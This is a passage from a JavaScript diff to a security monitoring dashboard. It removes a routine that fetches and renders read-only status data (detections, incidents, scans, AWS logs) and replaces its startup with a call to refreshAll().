-    securityScan: null,
-    aiAnalysis: null,
-    aiReports: null,
-    aws: null,
-    awsLogs: null,
-    config: null,
-  };
-
-  // All read-only fetches run concurrently; each failure is captured,
-  // never silently converted into a fake success.
-  await Promise.all([
-    apiGet("health").then((d) => { data.health = d; })
-      .catch((e) => { data.health = { error: e.message }; }),
-    apiGet("modules").then((d) => { data.modules = d; })
-      .catch((e) => { data.modules = { error: e.message }; }),
-    apiGet("sandbox").then((d) => { data.sandbox = d; })
-      .catch((e) => { data.sandbox = { error: e.message }; }),
-    apiGet("detections").then((d) => { data.detections = d; })
-      .catch((e) => { data.detections = { error: e.message }; }),
-    apiGet("incidents").then((d) => { data.incidents = d; })
-      .catch((e) => { data.incidents = { error: e.message }; }),
-    apiGet("securityScan").then((d) => { data.securityScan = d; })
-      .catch((e) => { data.securityScan = { error: e.message }; }),
-    apiGet("aiAnalysis").then((d) => { data.aiAnalysis = d; })
-      .catch((e) => { data.aiAnalysis = { error: e.message }; }),
-    apiGet("aiReports").then((d) => { data.aiReports = d; })
-      .catch((e) => { data.aiReports = { error: e.message }; }),
-    apiGet("aws").then((d) => { data.aws = d; })
-      .catch((e) => { data.aws = { error: e.message }; }),
-    apiGet("awsLogs").then((d) => { data.awsLogs = d; })
-      .catch((e) => { data.awsLogs = { error: e.message }; }),
-    apiGet("config").then((d) => { data.config = d; })
-      .catch((e) => { data.config = { error: e.message }; }),
-  ]);
-
-  const apiOnline = !!(data.health && data.health.ok && !data.health.error);
-
-  // Render every section from the collected data.
-  renderConnection(apiOnline ? data.health : null);
-  renderStatusGrid(data);
-
-  if (data.modules && data.modules.modules) {
-    renderModules(data.modules.modules);
-  } else {
-    renderModules(null);
-  }
-
-  renderDetections(data.detections);
-  renderIncidents(data.incidents);
-  renderSecurityScan(data.securityScan);
-  renderAIAnalysis(data.aiAnalysis);
-  renderAIReports(data.aiReports);
-  renderAWSStatus(data.aws);
-  renderAWSLogs(data.awsLogs);
-
-  statusHint.textContent = apiOnline
-    ? "Connected to the read-only backend API. No write or response actions are performed."
-    : "Backend API unavailable (" + (data.health.error || "connection failed") +
-      "). No data is fabricated \u2014 all sections show unavailability states.";
-
-  btnRefresh.disabled = false;
-  btnRefresh.textContent = "Refresh Status";
-}
-
-/* ---- Init: refresh button + conservative auto-refresh --------- */
-function initLiveStatus() {
-  btnRefresh.addEventListener("click", function () { refreshStatus(); });
-  refreshStatus();
-  setInterval(function () { refreshStatus(); }, AUTO_REFRESH_MS);
-}
-
-if (document.readyState === "loading") {
-  document.addEventListener("DOMContentLoaded", initLiveStatus);
-} else {
-  initLiveStatus();
+if (!document.querySelector || document.readyState === "complete") {
+    refreshAll();
 }
